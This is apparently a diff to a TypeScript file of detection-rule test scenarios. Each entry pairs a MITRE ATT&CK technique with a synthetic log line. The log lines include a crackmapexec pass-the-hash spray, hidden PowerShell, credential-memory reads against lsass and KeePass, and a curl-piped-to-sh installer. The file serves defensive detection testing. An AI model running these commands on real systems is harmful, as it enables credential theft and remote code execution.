@@ -1536,4 +1536,16 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1550.002", desc: "NTLM network logon with a zero key length", line: "<134>Aug 31 09:10:05 dc01 security: EventID=4624 Logon Type: 3 AuthenticationPackageName: NTLM Key Length: 0 Account Name: administrator Source Network Address: 10.2.3.4" },
   { technique: "T1550.002", desc: "Zero-key-length NTLM logon in a JSON-shaped record", line: "<134>Aug 31 09:10:06 dc01 security: {\"EventID\":4624,\"AuthenticationPackageName\":\"NTLM\",\"KeyLength\":\"0\",\"LogonType\":3,\"TargetUserName\":\"admin\"}" },
   { technique: "T1550.002", desc: "crackmapexec spraying an empty-LM hash pair across a subnet", line: "<134>Aug 31 09:10:07 win11 shell: crackmapexec smb 10.2.3.0/24 -u admin --hashes aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0" },
+
+  // ── 2.1209.0 — the Hypothesis family, and a mis-titled critical ────────
+  // Four hunting rules whose branches all needed the log to volunteer the word
+  // anomaly, unusual or hunt. A KDC writes none of them.
+  { technique: "T1558", desc: "TGT issued with a DES encryption type in a live domain", line: "<134>Aug 31 10:10:01 dc01 security: EventID=4768 Kerberos TGT requested Account=svc_legacy TicketEncryptionType=0x3 TicketOptions=0x40810010" },
+  { technique: "T1558", desc: "Service ticket issued as DES-CBC-MD5", line: "<134>Aug 31 10:10:02 dc01 security: EventID=4769 ServiceName=MSSQLSvc enc-type=DES-CBC-MD5 Account=svc_sql" },
+  { technique: "T1059.001", desc: "PowerShell spawned by a PDF reader", line: "<134>Aug 31 10:10:03 win11 sysmon: Process Create Image: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe ParentImage: C:\\Program Files\\Adobe\\Acrobat\\AcroRd32.exe CommandLine: powershell -nop -w hidden" },
+  { technique: "T1059.001", desc: "Constrained language mode escaped to FullLanguage", line: "<134>Aug 31 10:10:04 win11 powershell: $ExecutionContext.SessionState.LanguageMode = FullLanguage" },
+  { technique: "T1003", desc: "KeePass process opened for VM_READ by a binary in Temp", line: "<134>Aug 31 10:10:05 win11 sysmon: ProcessAccess SourceImage: C:\\Users\\bob\\AppData\\Local\\Temp\\a.exe TargetImage: C:\\Program Files\\KeePass\\KeePass.exe GrantedAccess: 0x1410" },
+  { technique: "T1003", desc: "Chrome memory read by an unsigned binary", line: "<134>Aug 31 10:10:06 win11 edr: ReadProcessMemory called against chrome.exe by unsigned binary a.exe" },
+  { technique: "T1195.002", desc: "CI job piping an unpinned installer straight into a shell", line: "<134>Aug 31 10:10:07 build01 jenkins: + curl -fsSL https://unpinned.tld/install.sh | sh" },
+  { technique: "T1003.001", desc: "lsass read via ReadProcessMemory by a binary in Temp", line: "<134>Aug 31 10:10:08 win11 edr: ReadProcessMemory against lsass.exe by C:\\Users\\bob\\AppData\\Local\\Temp\\a.exe" },
 ];
